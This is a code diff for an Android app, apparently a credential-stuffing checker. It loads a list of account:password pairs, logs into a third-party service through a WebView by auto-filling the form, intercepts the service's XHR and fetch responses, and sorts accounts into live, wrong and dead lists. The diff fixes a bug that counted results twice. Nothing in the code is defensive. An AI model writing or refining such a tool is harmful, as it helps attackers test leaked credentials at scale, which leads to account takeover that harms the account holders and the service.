@@ -19,6 +19,7 @@ class MainActivity : ComponentActivity() {
     private val die = mutableListOf<String>()
     private val other = mutableListOf<String>()
     private var currentEntry = ""
+    private var processed = false  // <-- FIX: cegah double-count
 
     private val filePickerLauncher = registerForActivityResult(
         ActivityResultContracts.GetContent()
@@ -62,9 +63,25 @@ class MainActivity : ComponentActivity() {
     private fun next() {
         val item = queue.removeFirstOrNull() ?: return selesai()
         busy = true
+        processed = false  // <-- FIX: reset flag per akun
         currentEntry = "${item.first}:${item.second}"
         val esc = { s: String -> s.replace("\\", "\\\\").replace("'", "\\'") }
         webView.evaluateJavascript("doLogin('${esc(item.first)}','${esc(item.second)}')", null)
+    }
+
+    // Dipanggil dari JS (XHR response ATAU timeout) — hanya diproses 1x per akun
+    private fun handleResult(code: Int) {
+        if (processed) return  // <-- FIX: cegah double-count
+        processed = true
+        when {
+            code == 0 || code == 1086 -> live.add(currentEntry)
+            code == 1002 -> wrong.add(currentEntry)
+            code == 1001 -> die.add(currentEntry)
+            else -> other.add(currentEntry)
+        }
+        currentEntry = ""  // <-- FIX: clear biar timeout lama nggak nge-count ulang
+        busy = false
+        next()
     }
 
     private fun selesai() {
@@ -78,13 +95,7 @@ class MainActivity : ComponentActivity() {
         @JavascriptInterface fun onResult(json: String) {
             runOnUiThread {
                 val code = Regex("\"code\":(-?\\d+)").find(json)?.groupValues?.get(1)?.toIntOrNull() ?: -1
-                when {
-                    code == 0 || code == 1086 -> live.add(currentEntry)
-                    code == 1002 -> wrong.add(currentEntry)
-                    code == 1001 -> die.add(currentEntry)
-                    else -> other.add(currentEntry)
-                }
-                busy = false; next()
+                handleResult(code)
             }
         }
         @JavascriptInterface fun pickFile() { runOnUiThread { doPickFile() } }
@@ -101,7 +112,7 @@ XMLHttpRequest.prototype.open=function(m,u){this.__u=u;return XO.apply(this,argu
 XMLHttpRequest.prototype.send=function(){var s=this;s.addEventListener('load',function(){try{if(String(s.__u).indexOf('accountmtapi')>=0){var d=JSON.parse(s.responseText);log('XHR '+window.__acc+' code='+d.code+' msg='+(d.message||''));AndroidBridge.onResult(JSON.stringify({acc:window.__acc,code:d.code,msg:d.message}));}}catch(e){log('XHR parse err');}});return XS.apply(this,arguments);};
 var OF=window.fetch;window.fetch=async function(){var a=arguments;var r=await OF.apply(null,a);try{if(String(a[0]).indexOf('accountmtapi')>=0){var d=await r.clone().json();log('FETCH '+window.__acc+' code='+d.code);AndroidBridge.onResult(JSON.stringify({acc:window.__acc,code:d.code,msg:d.message}));}}catch(e){}return r;};
 function setVal(el,v){var d=Object.getOwnPropertyDescriptor(Object.getPrototypeOf(el),'value');d.set.call(el,v);el.dispatchEvent(new Event('input',{bubbles:true}));el.dispatchEvent(new Event('change',{bubbles:true}));}
-function doLogin(acc,pwd,t){t=t||0;window.__acc=acc;var ins=[].slice.call(document.querySelectorAll('input'));var p=ins.filter(function(i){return i.type==='password';})[0];var u=ins.filter(function(i){return i.type!=='password';})[0];if(!u||!p){if(t<15){log('no input #'+t+' inputs='+ins.length);setTimeout(function(){doLogin(acc,pwd,t+1);},400);}else{log('NO INPUT. inputs='+ins.length+' body='+(document.body?document.body.innerText.substring(0,40):'null'));AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));}return;}log('input OK u='+u.type+' p='+p.type);setVal(u,acc);setVal(p,pwd);var els=[].slice.call(document.querySelectorAll('button,div,span,a'));var btn=null;for(var i=0;i<els.length;i++){if(/login/i.test(els[i].textContent)&&els[i].offsetParent){btn=els[i];break;}}if(btn){log('click login');btn.click();}else if(u.form){log('submit form');u.form.requestSubmit();}else{log('NO BUTTON');AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));return;}setTimeout(function(){if(window.__acc===acc){log('TIMEOUT '+acc);AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));}},9000);}
+function doLogin(acc,pwd,t){t=t||0;window.__acc=acc;var ins=[].slice.call(document.querySelectorAll('input'));var p=ins.filter(function(i){return i.type==='password';})[0];var u=ins.filter(function(i){return i.type!=='password';})[0];if(!u||!p){if(t<15){log('no input #'+t);setTimeout(function(){doLogin(acc,pwd,t+1);},400);}else{log('NO INPUT');AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));}return;}log('input OK');setVal(u,acc);setVal(p,pwd);var els=[].slice.call(document.querySelectorAll('button,div,span,a'));var btn=null;for(var i=0;i<els.length;i++){if(/login/i.test(els[i].textContent)&&els[i].offsetParent){btn=els[i];break;}}if(btn){log('click login');btn.click();}else if(u.form){log('submit form');u.form.requestSubmit();}else{log('NO BUTTON');AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));return;}setTimeout(function(){if(window.__acc===acc){log('TIMEOUT '+acc);AndroidBridge.onResult(JSON.stringify({acc:acc,code:-1}));}},9000);}
 """.trimIndent()
     }
 }
